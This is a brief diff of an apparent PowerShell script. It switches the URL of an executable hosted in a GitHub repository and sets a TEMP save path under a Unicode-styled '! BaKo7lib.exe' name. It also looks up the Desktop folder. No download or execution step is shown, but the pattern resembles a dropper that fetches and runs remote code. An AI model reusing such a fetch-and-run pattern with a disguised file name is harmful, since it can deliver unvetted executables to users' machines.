@@ -1,5 +1,5 @@
 $exe = "$env:TEMP\! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯.exe"
-$url = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
+$url = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯.exe"
 
 $desktop = [Environment]::GetFolderPath("Desktop")
 
